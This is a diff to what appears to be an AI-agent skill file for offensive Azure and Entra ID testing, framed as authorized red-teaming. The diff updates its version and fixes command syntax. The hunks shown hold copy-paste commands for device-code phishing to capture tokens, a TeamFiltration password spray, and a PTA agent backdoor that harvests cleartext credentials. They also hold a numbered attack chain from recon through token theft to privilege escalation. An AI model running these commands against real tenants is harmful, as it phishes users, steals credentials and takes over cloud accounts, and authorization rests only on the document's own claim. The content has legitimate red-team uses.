@@ -1,7 +1,7 @@
 ---
 name: godmode-azure-entra
 description: "Azure and Entra ID (Azure AD) offensive testing for authorized cloud red-team engagements: tenant and directory recon (AADInternals, ROADtools/roadrecon), device-code and OAuth consent phishing to capture tokens and Primary Refresh Tokens, rogue device registration, managed-identity and service-principal abuse, Azure RBAC and directory-role privilege escalation, Microsoft Graph API abuse, and hybrid identity attacks (Entra Connect, Pass-Through Authentication, Seamless SSO). Covers token theft/replay, Conditional Access realities, and sign-in log detection. Load when a tenant, M365, Azure subscription, or Entra ID is in scope, or you hold a token/credential/managed identity and need to recon, phish, escalate, or pivot."
-version: "1.1.0"
+version: "1.2.0"
 last_verified: "2026-12-25"
 category: cloud
 surface: "Microsoft Entra ID (Azure AD) / Azure"
@@ -168,11 +168,10 @@ All interactive and non-interactive sign-ins land in Entra sign-in logs with dev
 The OAuth device-code flow is meant for input-constrained devices: the app shows a code, the user enters it at `microsoft.com/devicelogin` and signs in, and the app polls for a token. Attackers start the flow, send the victim the legit Microsoft URL + code, and when the victim authenticates, the *attacker's* poll receives the tokens — including a refresh token (and often a PRT if a device is involved). The victim sees a genuine Microsoft page, which is what makes it effective. Microsoft tracks actors (e.g. Storm-2372) abusing this.
 
 ```powershell
-# AADInternals: initiate device-code flow and capture tokens after the victim authenticates
-$body = Get-AADIntDeviceCode -ClientId <client> -Resource https://graph.microsoft.com
-# -> show $body.user_code + https://microsoft.com/devicelogin to the (authorized) target
-# poll for tokens:
-$tokens = Get-AADIntAccessTokenWithDeviceCode -DeviceCode $body.device_code
+# AADInternals: device-code flow — the Get-AADIntAccessTokenFor* cmdlets take -UseDeviceCode and
+# print the user_code + https://microsoft.com/devicelogin, then poll until the target authenticates.
+# (There is no Get-AADIntDeviceCode / Get-AADIntAccessTokenWithDeviceCode cmdlet.)
+$tokens = Get-AADIntAccessTokenForMSGraph -UseDeviceCode -SaveToCache
 ```
 
 ```bash
@@ -204,8 +203,9 @@ Mitigated by restricting user consent to verified publishers / admin-approval wo
 ### Password/token spray
 
 ```bash
-# TeamFiltration / MFASweep-style spraying against Entra (respect lockout + ROE)
-teamfiltration --spray --users users.txt --password 'Season2026!' --throttle
+# TeamFiltration spray against Entra (respect lockout + ROE). --outpath/--config are required;
+# the userlist comes from the config; pace with --sleep-min/--sleep-max (there is no --throttle).
+TeamFiltration --outpath ./out --config TeamFiltration.json --spray --passwords pw.txt --sleep-min 120 --sleep-max 200 --shuffle-users
 # AADInternals token acquisition for a validated credential:
 #   Get-AADIntAccessTokenForAADGraph / ForMSGraph -Credentials $cred
 ```
@@ -248,7 +248,7 @@ curl -s -H "Authorization: Bearer $TOKEN" https://graph.microsoft.com/v1.0/direc
 ### Hybrid identity attacks
 
 - **Entra Connect server:** a high-value on-prem box — compromising it can expose the sync account (directory write) and, in some configs, credential material; it bridges on-prem AD and the tenant.
-- **Pass-Through Authentication (PTA):** AADInternals can backdoor a PTA agent to harvest cleartext credentials as users authenticate (`Install-AADIntPTASpy`) — on-prem foothold → cloud credential capture.
+- **Pass-Through Authentication (PTA):** AADInternals can backdoor a PTA agent to harvest cleartext credentials as users authenticate (`Install-AADIntPTASpy`, in the companion **AADInternals-Endpoints** module) — on-prem foothold → cloud credential capture.
 - **Seamless SSO (`AZUREADSSOACC$`):** the computer account's Kerberos key can be used to forge Silver Tickets for the SSO endpoint, enabling cloud impersonation from on-prem.
 
 These are the bidirectional bridges: cloud compromise can reach on-prem and vice-versa.
@@ -257,7 +257,7 @@ These are the bidirectional bridges: cloud compromise can reach on-prem and vice
 
 ## Command Arsenal
 
-The commands above cover the common path. The **full, copy-paste arsenal** — the well-known first-party/**FOCI** client IDs, outsider recon (AADInternals/OIDC metadata), every token-acquisition path (device-code via AADInternals/roadtx/TokenTactics/TokenSmith/EntraTokenAid, consent via GraphRunner, spray via TeamFiltration), rogue device + PRT (`roadtx device/prt`), authenticated recon (roadrecon, az CLI, Graph SDK), the directory-role / app-SP / Azure-RBAC / managed-identity privesc set, the managed-identity IMDS dance (VM vs App Service endpoints), Graph API abuse, and the hybrid (Entra Connect / PTA / Seamless SSO / Golden SAML) kit — is in [`arsenal.md`](arsenal.md). Load it when you need the exhaustive set.
+The commands above cover the common path. The **full, copy-paste arsenal** — the well-known first-party/**FOCI** client IDs, outsider recon (AADInternals/OIDC metadata), every token-acquisition path (device-code via AADInternals/roadtx/TokenTactics/TokenSmith/EntraTokenAid, consent via GraphRunner, spray via TeamFiltration), rogue device + PRT (`roadtx device/prt`), authenticated recon (roadrecon, az CLI, Graph SDK), the directory-role / app-SP / Azure-RBAC / managed-identity privesc set, the managed-identity IMDS dance (VM vs App Service endpoints), Graph API abuse, and the hybrid (Entra Connect / PTA / Seamless SSO / Golden SAML) kit — is in [`arsenal.md`](arsenal.md). Load it when you need the full set.
 
 Token-tooling selection guide:
 - **FOCI refresh-token exchange** (one RT → many first-party tokens): TokenTactics v2 — the Microsoft Authentication Broker client (`29d9ed98-...`) is the Storm-2372 favourite because its RT enables device registration → PRT.
@@ -335,7 +335,7 @@ Verify any CVE against Microsoft's advisory; most Entra findings are configurati
 # 1. outsider recon
 Invoke-AADIntReconAsOutsider -DomainName target.com
 # 2. token via device-code (authorized target / test user)
-roadtx devicecode -c <client_id> -r msgraph         # or AADInternals Get-AADIntDeviceCode
+roadtx devicecode -c <client_id> -r msgraph         # or AADInternals: Get-AADIntAccessTokenForMSGraph -UseDeviceCode
 # 3. authenticated directory map
 roadrecon auth --device-code && roadrecon gather && roadrecon gui
 # 4. escalate: add SP credential / grant role / abuse managed identity (gate + revert)
